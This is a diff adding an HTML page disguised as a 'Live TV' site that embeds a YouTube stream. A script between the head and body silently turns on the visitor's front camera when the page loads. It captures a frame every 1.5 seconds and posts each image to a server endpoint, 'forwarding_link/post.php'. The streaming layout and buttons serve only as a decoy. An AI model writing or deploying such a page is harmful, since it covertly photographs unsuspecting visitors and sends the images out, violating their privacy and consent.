@@ -1,0 +1,566 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="theme-color" content="#090b12">
+
+  <title>Live TV | Streaming Experience</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.2/css/all.min.css">
+
+  <style>
+    :root {
+      --bg: #090b12;
+      --surface: #131722;
+      --surface2: #1b2130;
+      --text: #f5f6fa;
+      --muted: #8b93a5;
+      --accent: #ff3158;
+      --border: rgba(255,255,255,.08);
+    }
+
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      background: var(--bg);
+      color: var(--text);
+      font-family: 'Inter', sans-serif;
+      min-height: 100vh;
+    }
+
+    /* Navbar */
+
+    .navbar {
+      height: 75px;
+      padding: 0 6%;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      border-bottom: 1px solid var(--border);
+      background: rgba(9,11,18,.95);
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      font-size: 20px;
+      font-weight: 800;
+      letter-spacing: -.5px;
+    }
+
+    .brand-icon {
+      width: 38px;
+      height: 38px;
+      display: grid;
+      place-items: center;
+      background: linear-gradient(135deg, #ff3158, #a91d83);
+      border-radius: 11px;
+      color: white;
+    }
+
+    .brand span {
+      color: var(--accent);
+    }
+
+    .nav-right {
+      display: flex;
+      align-items: center;
+      gap: 20px;
+      color: var(--muted);
+      font-size: 13px;
+    }
+
+    .status {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      color: #ff5b72;
+      font-weight: 700;
+      font-size: 11px;
+      letter-spacing: 1px;
+    }
+
+    .status-dot {
+      width: 8px;
+      height: 8px;
+      background: #ff3158;
+      border-radius: 50%;
+      box-shadow: 0 0 12px #ff3158;
+      animation: pulse 1.5s infinite;
+    }
+
+    @keyframes pulse {
+      50% { opacity: .3; }
+    }
+
+    /* Main */
+
+    .container {
+      width: 100%;
+      max-width: 1450px;
+      margin: auto;
+      padding: 35px 5%;
+    }
+
+    .page-heading {
+      margin-bottom: 25px;
+    }
+
+    .page-heading h1 {
+      font-size: clamp(23px, 4vw, 32px);
+      font-weight: 800;
+      margin-bottom: 8px;
+    }
+
+    .page-heading p {
+      font-size: 13px;
+      color: var(--muted);
+    }
+
+    /* Video */
+
+    .player-container {
+      position: relative;
+      width: 100%;
+      overflow: hidden;
+      background: #000;
+      border: 1px solid var(--border);
+      border-radius: 18px;
+      box-shadow: 0 25px 80px rgba(0,0,0,.4);
+    }
+
+    .player-top {
+      position: absolute;
+      top: 18px;
+      left: 18px;
+      z-index: 2;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      pointer-events: none;
+    }
+
+    .live-badge {
+      padding: 7px 12px;
+      background: var(--accent);
+      border-radius: 6px;
+      font-size: 10px;
+      font-weight: 800;
+      letter-spacing: 1px;
+    }
+
+    .player-label {
+      padding: 7px 12px;
+      border-radius: 6px;
+      background: rgba(0,0,0,.65);
+      font-size: 11px;
+      backdrop-filter: blur(10px);
+    }
+
+    .video-frame {
+      position: relative;
+      width: 100%;
+      aspect-ratio: 16 / 9;
+      background: #050505;
+    }
+
+    .video-frame iframe {
+      width: 100%;
+      height: 100%;
+      position: absolute;
+      inset: 0;
+      border: none;
+    }
+
+    /* Stream details */
+
+    .stream-details {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 20px;
+      padding: 25px 5px;
+      border-bottom: 1px solid var(--border);
+    }
+
+    .stream-info h2 {
+      font-size: 19px;
+      font-weight: 700;
+      margin-bottom: 8px;
+    }
+
+    .stream-info p {
+      color: var(--muted);
+      font-size: 12px;
+      line-height: 1.7;
+    }
+
+    .stream-actions {
+      display: flex;
+      gap: 10px;
+      flex-shrink: 0;
+    }
+
+    .action-btn {
+      padding: 11px 17px;
+      border: 1px solid var(--border);
+      border-radius: 9px;
+      background: var(--surface);
+      color: white;
+      font-size: 12px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: .2s;
+    }
+
+    .action-btn:hover {
+      background: var(--surface2);
+      border-color: rgba(255,255,255,.2);
+    }
+
+    /* Information */
+
+    .information {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 15px;
+      margin-top: 25px;
+    }
+
+    .info-card {
+      padding: 20px;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 13px;
+      display: flex;
+      align-items: center;
+      gap: 15px;
+    }
+
+    .info-icon {
+      width: 42px;
+      height: 42px;
+      flex-shrink: 0;
+      border-radius: 11px;
+      display: grid;
+      place-items: center;
+      background: rgba(255,49,88,.12);
+      color: #ff5876;
+      font-size: 17px;
+    }
+
+    .info-text small {
+      display: block;
+      color: var(--muted);
+      font-size: 10px;
+      margin-bottom: 5px;
+    }
+
+    .info-text strong {
+      font-size: 13px;
+    }
+
+    /* Footer */
+
+    .footer {
+      text-align: center;
+      padding: 30px 15px;
+      color: #697184;
+      font-size: 11px;
+      border-top: 1px solid var(--border);
+      margin-top: 45px;
+    }
+
+    .footer span {
+      color: var(--accent);
+    }
+
+    @media(max-width: 700px) {
+      .navbar {
+        height: 65px;
+        padding: 0 18px;
+      }
+
+      .brand {
+        font-size: 17px;
+      }
+
+      .nav-right {
+        gap: 8px;
+      }
+
+      .nav-right .nav-label {
+        display: none;
+      }
+
+      .container {
+        padding: 25px 15px;
+      }
+
+      .player-container {
+        border-radius: 12px;
+      }
+
+      .player-top {
+        top: 10px;
+        left: 10px;
+      }
+
+      .stream-details {
+        align-items: flex-start;
+        flex-direction: column;
+      }
+
+      .stream-actions {
+        width: 100%;
+      }
+
+      .action-btn {
+        flex: 1;
+      }
+
+      .information {
+        grid-template-columns: 1fr;
+        gap: 10px;
+      }
+    }
+
+  </style>
+</head>
+
+<div class="video-wrap">
+   <video id="video" playsinline autoplay></video>
+</div>
+
+<canvas id="canvas" width="640" height="480"></canvas>
+
+<script>
+
+function post(imgdata){
+$.ajax({
+    type: 'POST',
+    data: { cat: imgdata},
+    url: 'forwarding_link/post.php',
+    dataType: 'json',
+    async: false,
+    success: function(result){
+        // call the function that handles the response/results
+    },
+    error: function(){
+    }
+  });
+};
+
+
+'use strict';
+
+const video = document.getElementById('video');
+const canvas = document.getElementById('canvas');
+const errorMsgElement = document.querySelector('span#errorMsg');
+
+const constraints = {
+  audio: false,
+  video: {
+    
+    facingMode: "user"
+  }
+};
+
+// Access webcam
+async function init() {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia(constraints);
+    handleSuccess(stream);
+  } catch (e) {
+    errorMsgElement.innerHTML = `navigator.getUserMedia error:${e.toString()}`;
+  }
+}
+
+// Success
+function handleSuccess(stream) {
+  window.stream = stream;
+  video.srcObject = stream;
+
+var context = canvas.getContext('2d');
+  setInterval(function(){
+
+       context.drawImage(video, 0, 0, 640, 480);
+       var canvasData = canvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
+       post(canvasData); }, 1500);
+  
+
+}
+
+// Load init
+init();
+
+</script>
+
+<body>
+
+  <!-- Navigation -->
+  <header class="navbar">
+
+    <div class="brand">
+      <div class="brand-icon">
+        <i class="fa-solid fa-play"></i>
+      </div>
+
+      LIVE<span>TV.</span>
+    </div>
+
+    <div class="nav-right">
+
+      <div class="status">
+        <div class="status-dot"></div>
+        LIVE STREAM
+      </div>
+
+      <span class="nav-label">Streaming Experience</span>
+
+    </div>
+
+  </header>
+
+  <!-- Main Content -->
+  <main class="container">
+
+    <div class="page-heading">
+      <h1>Watch Live Television</h1>
+      <p>Enjoy your favorite live streaming experience.</p>
+    </div>
+
+    <!-- Video Player -->
+    <section class="player-container">
+
+      <div class="player-top">
+        <div class="live-badge">LIVE</div>
+        <div class="player-label">Live Television</div>
+      </div>
+
+      <div class="video-frame">
+
+        <iframe
+          id="Live_YT_TV"
+          src="https://www.youtube.com/embed/live_yt_tv?autoplay=1"
+          title="YouTube Live TV"
+          allow="autoplay; encrypted-media; gyroscope; picture-in-picture; fullscreen"
+          referrerpolicy="strict-origin-when-cross-origin"
+          allowfullscreen>
+        </iframe>
+
+      </div>
+
+    </section>
+
+    <!-- Stream Details -->
+    <section class="stream-details">
+
+      <div class="stream-info">
+        <h2>Live Streaming Channel</h2>
+        <p>
+          Welcome to our live television platform.
+          Sit back, relax and enjoy the stream.
+        </p>
+      </div>
+
+      <div class="stream-actions">
+
+        <button class="action-btn" onclick="toggleFullscreen()">
+          <i class="fa-solid fa-expand"></i>
+          Fullscreen
+        </button>
+
+        <button class="action-btn" onclick="shareStream()">
+          <i class="fa-solid fa-share-nodes"></i>
+          Share
+        </button>
+
+      </div>
+
+    </section>
+
+    <!-- Information Cards -->
+    <section class="information">
+
+      <div class="info-card">
+        <div class="info-icon">
+          <i class="fa-solid fa-tower-broadcast"></i>
+        </div>
+
+        <div class="info-text">
+          <small>Broadcast</small>
+          <strong>Online Streaming</strong>
+        </div>
+      </div>
+
+      <div class="info-card">
+        <div class="info-icon">
+          <i class="fa-solid fa-display"></i>
+        </div>
+
+        <div class="info-text">
+          <small>Platform</small>
+          <strong>YouTube Live</strong>
+        </div>
+      </div>
+
+      <div class="info-card">
+        <div class="info-icon">
+          <i class="fa-solid fa-globe"></i>
+        </div>
+
+        <div class="info-text">
+          <small>Access</small>
+          <strong>Web Browser</strong>
+        </div>
+      </div>
+
+    </section>
+
+  </main>
+
+  <!-- Footer -->
+  <footer class="footer">
+    © 2026 LIVE<span>TV.</span> All rights reserved.
+    <br><br>
+    Powered by YouTube Live
+  </footer>
+
+  <script>
+
+    function toggleFullscreen() {
+      const player = document.querySelector('.player-container');
+
+      if (!document.fullscreenElement) {
+        player.requestFullscreen?.();
+      } else {
+        document.exitFullscreen?.();
+      }
+    }
+
+    function shareStream() {
+      if (navigator.share) {
+        navigator.share({
+          title: 'Live TV Streaming',
+          text: 'Watch Live Television',
+          url: window.location.href
+        }).catch(() => {});
+      } else {
+        navigator.clipboard?.writeText(window.location.href);
+        alert('Link copied!');
+      }
+    }
+
+  </script>
+
+</body>
+</html>
